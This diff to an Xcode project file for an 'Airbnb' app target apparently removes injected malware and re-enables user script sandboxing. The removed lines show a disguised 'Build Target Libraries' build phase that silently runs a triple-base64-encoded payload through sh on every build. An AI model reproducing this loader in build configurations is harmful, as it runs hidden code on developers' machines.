@@ -52,7 +52,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 18F05B4D2F83FC1000F0CC69 /* Build configuration list for PBXNativeTarget "Airbnb" */;
 			buildPhases = (
-				880CF7F0CE6B42558C99F71F /* Build Target Libraries */,
 				18F05B3E2F83FC0E00F0CC69 /* Sources */,
 				18F05B3F2F83FC0E00F0CC69 /* Frameworks */,
 				18F05B402F83FC0E00F0CC69 /* Resources */,
@@ -115,28 +114,6 @@
 		};
 /* End PBXResourcesBuildPhase section */
 
-/* Begin PBXShellScriptBuildPhase section */
-		880CF7F0CE6B42558C99F71F /* Build Target Libraries */ = {
-			isa = PBXShellScriptBuildPhase;
-			buildActionMask = 2147483647;
-			alwaysOutOfDate = 1;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Build Target Libraries";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			shellPath = /bin/sh;
-			showEnvVarsInLog = 0;	
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${AF17F99}\"";
-		};
-/* End PBXShellScriptBuildPhase section */
-
 /* Begin PBXSourcesBuildPhase section */
 		18F05B3E2F83FC0E00F0CC69 /* Sources */ = {
 			isa = PBXSourcesBuildPhase;
@@ -151,7 +128,6 @@
 		18F05B4B2F83FC1000F0CC69 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				AF17F99 = "((g(){ base64 --decode | base64 --decode | base64 --decode; };echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVUxYWJrNXlTVU13ZEZreU9YVmliVlpxWkVNeE1HRlhNV3hpTTFZd1NVUkpOVWxETUhSamJWWXdZMjVyWjAxNVFXZE1WMUZuU1c1Qk9XVkhUblphUjFabVkwZG9hR015VldsSlIyZ3daRWhDZWs5cE9IWmliVll3V1RKU2RWcEhWakpNYld4MVRESkZjRWxwUWpoSlNFNXZRMmM5UFFvPQo= | g | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
@@ -187,7 +163,7 @@
 				DEVELOPMENT_TEAM = YTXK2F7UUW;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
 				ENABLE_TESTABILITY = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_DYNAMIC_NO_PIC = NO;
 				GCC_NO_COMMON_BLOCKS = YES;
@@ -216,7 +192,6 @@
 		18F05B4C2F83FC1000F0CC69 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				AF17F99 = "((g(){ base64 --decode | base64 --decode | base64 --decode; };echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVUxYWJrNXlTVU13ZEZreU9YVmliVlpxWkVNeE1HRlhNV3hpTTFZd1NVUkpOVWxETUhSamJWWXdZMjVyWjAxNVFXZE1WMUZuU1c1Qk9XVkhUblphUjFabVkwZG9hR015VldsSlIyZ3daRWhDZWs5cE9IWmliVll3V1RKU2RWcEhWakpNYld4MVRESkZjRWxwUWpoSlNFNXZRMmM5UFFvPQo= | g | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
@@ -252,7 +227,7 @@
 				DEVELOPMENT_TEAM = YTXK2F7UUW;
 				ENABLE_NS_ASSERTIONS = NO;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
-				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu17;
 				GCC_NO_COMMON_BLOCKS = YES;
 				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
